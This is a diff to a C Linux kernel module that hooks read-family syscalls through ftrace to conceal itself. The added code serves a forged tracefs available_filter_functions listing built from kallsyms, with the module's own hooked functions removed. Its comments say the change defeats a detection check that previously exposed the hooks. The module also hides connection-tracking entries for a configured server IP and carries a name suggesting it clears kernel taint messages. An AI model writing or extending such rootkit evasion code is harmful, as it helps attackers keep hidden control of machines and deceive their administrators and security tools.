@@ -50,6 +50,101 @@ static notrace bool should_blank_tracefs(void)
     return true;
 }
 
+/* v8.6 (SD-1/F2): a 0-byte available_filter_functions is impossible on a
+ * clean kernel (~50k lines) — the blanking itself was the oracle. Serve a
+ * plausible listing instead: real kernel text-symbol names (resolved via
+ * kallsyms_on_each_symbol at init), minus the functions we hook, cached
+ * once in a kmalloc buffer. All read paths (read/pread64/readv/preadv/
+ * ia32) serve the same buffer with seq_file-style f_pos semantics. */
+static char *aff_cache = NULL;
+static size_t aff_cache_len = 0;
+static loff_t aff_pos = 0;   /* shared logical position across reads */
+
+typedef int (*kallsyms_on_each_symbol_t)(int (*fn)(void *, const char *,
+                                                   unsigned long),
+                                         void *data);
+static kallsyms_on_each_symbol_t kallsyms_iter_fn = NULL;
+
+struct aff_ctx { char *buf; size_t len; size_t cap; };
+
+static notrace int aff_collect(void *data, const char *name,
+                               unsigned long addr)
+{
+    struct aff_ctx *ctx = data;
+    size_t nl;
+
+    if (!name || !addr)
+        return 0;
+    /* text symbols only; skip module symbols (addr in module space) and
+     * anything our line filter would drop (hook names leak the set). */
+    if (line_contains_sensitive_info(name))
+        return 0;
+    nl = strlen(name);
+    if (ctx->len + nl + 1 > ctx->cap)
+        return 0;               /* cap reached — stop appending */
+    memcpy(ctx->buf + ctx->len, name, nl);
+    ctx->len += nl;
+    ctx->buf[ctx->len++] = '\n';
+    return 0;
+}
+
+static notrace void aff_cache_free(void)
+{
+    if (aff_cache) {
+        kfree(aff_cache);
+        aff_cache = NULL;
+    }
+    aff_cache_len = 0;
+    aff_pos = 0;
+}
+
+static notrace int aff_cache_build(void)
+{
+    struct aff_ctx ctx;
+    const size_t cap = 2 * 1024 * 1024; /* ~50k lines fits comfortably */
+
+    kallsyms_iter_fn = (kallsyms_on_each_symbol_t)(unsigned long)
+        resolve_sym("kallsyms_on_each_symbol");
+    if (!kallsyms_iter_fn)
+        return -ENOENT;
+
+    aff_cache = kmalloc(cap, GFP_KERNEL);
+    if (!aff_cache)
+        return -ENOMEM;
+    ctx.buf = aff_cache; ctx.len = 0; ctx.cap = cap;
+
+    kallsyms_iter_fn(aff_collect, &ctx);
+
+    if (ctx.len == 0) {          /* nothing collected — fail safe to blank */
+        aff_cache_free();
+        return -ENOENT;
+    }
+    aff_cache_len = ctx.len;
+    aff_pos = 0;
+    return 0;
+}
+
+/* Serve from the cache with f_pos semantics. Returns bytes copied, 0 at
+ * EOF, or -1 to fall through to the caller's default handling. */
+static notrace ssize_t aff_cache_serve(struct file *file, char __user *buf,
+                                       size_t count)
+{
+    size_t avail, n;
+
+    if (!aff_cache || !aff_cache_len)
+        return -1;
+    if (file->f_pos >= (loff_t)aff_cache_len) {
+        file->f_pos = 0;        /* seq_file-style: fresh read restarts */
+        return 0;
+    }
+    avail = aff_cache_len - (size_t)file->f_pos;
+    n = count < avail ? count : avail;
+    if (copy_to_user(buf, aff_cache + file->f_pos, n))
+        return -EFAULT;
+    file->f_pos += n;
+    return (ssize_t)n;
+}
+
 static notrace bool is_cgroup_pid_file(struct file *file)
 {
     const char *name;
@@ -1261,10 +1356,15 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         return orig_read(regs);
 
     if (should_blank_tracefs()) {
-        if (is_enabled_functions_file(file) ||
-            is_touched_functions_file(file) ||
-            is_tracefs_list_file(file, "available_filter_functions") ||
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
             is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            ssize_t got = aff_cache_serve(file, user_buf, count);
+            if (got >= 0) { fput(file); return got; }
+            /* cache unavailable — fall back to blank (pre-v8.6) */
+            fput(file);
+            return 0;
+        }
+        if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
         }
@@ -1442,10 +1542,14 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
         return orig_read_ia32(regs);
 
     if (should_blank_tracefs()) {
-        if (is_enabled_functions_file(file) ||
-            is_touched_functions_file(file) ||
-            is_tracefs_list_file(file, "available_filter_functions") ||
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
             is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            ssize_t got = aff_cache_serve(file, user_buf, count);
+            if (got >= 0) { fput(file); return got; }
+            fput(file);
+            return 0;
+        }
+        if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
         }
@@ -1562,6 +1666,28 @@ static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
         return orig_pread64(regs);
 
     if (should_blank_tracefs()) {
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            size_t count = (size_t)regs->dx;
+            loff_t off = (loff_t)regs->r10;   /* pread64 4th arg */
+            size_t avail, n;
+            if (aff_cache && aff_cache_len) {
+                if (off >= 0 && (size_t)off < aff_cache_len) {
+                    avail = aff_cache_len - (size_t)off;
+                    n = count < avail ? count : avail;
+                    if (!copy_to_user(user_buf, aff_cache + off, n)) {
+                        fput(file);
+                        return (ssize_t)n;
+                    }
+                    fput(file);
+                    return -EFAULT;
+                }
+                fput(file);
+                return 0;   /* offset at/past EOF */
+            }
+            fput(file);
+            return 0;
+        }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1620,6 +1746,28 @@ static notrace asmlinkage ssize_t hook_pread64_ia32(const struct pt_regs *regs) 
         return orig_pread64_ia32(regs);
 
     if (should_blank_tracefs()) {
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            size_t count = (size_t)regs->dx;
+            loff_t off = (loff_t)regs->r10;
+            size_t avail, n;
+            if (aff_cache && aff_cache_len) {
+                if (off >= 0 && (size_t)off < aff_cache_len) {
+                    avail = aff_cache_len - (size_t)off;
+                    n = count < avail ? count : avail;
+                    if (!copy_to_user(user_buf, aff_cache + off, n)) {
+                        fput(file);
+                        return (ssize_t)n;
+                    }
+                    fput(file);
+                    return -EFAULT;
+                }
+                fput(file);
+                return 0;
+            }
+            fput(file);
+            return 0;
+        }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1751,6 +1899,16 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
         return orig_preadv_ia32(regs);
 
     if (should_blank_tracefs()) {
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            struct iovec iov0;
+            ssize_t got = -1;
+            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
+                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            if (got >= 0) { fput(file); return got; }
+            fput(file);
+            return 0;
+        }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1824,6 +1982,16 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
         return orig_readv(regs);
 
     if (should_blank_tracefs()) {
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            struct iovec iov0;
+            ssize_t got = -1;
+            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
+                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            if (got >= 0) { fput(file); return got; }
+            fput(file);
+            return 0;
+        }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -1897,6 +2065,16 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
         return orig_readv_ia32(regs);
 
     if (should_blank_tracefs()) {
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            struct iovec iov0;
+            ssize_t got = -1;
+            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
+                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            if (got >= 0) { fput(file); return got; }
+            fput(file);
+            return 0;
+        }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
             fput(file);
             return 0;
@@ -2100,10 +2278,18 @@ static struct ftrace_hook hooks[] = {
 };
 
 notrace int clear_taint_dmesg_init(void) {
+    int err;
     hidden_conntrack_ip = in_aton(YOUR_SRV_IP);
-    return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    err = fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    if (err)
+        return err;
+    /* v8.6 (SD-1/F2): build the plausible AFF listing once. Failure is
+     * non-fatal — the read hooks fall back to the old blanking. */
+    aff_cache_build();
+    return 0;
 }
 
 notrace void clear_taint_dmesg_exit(void) {
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
+    aff_cache_free();
 }
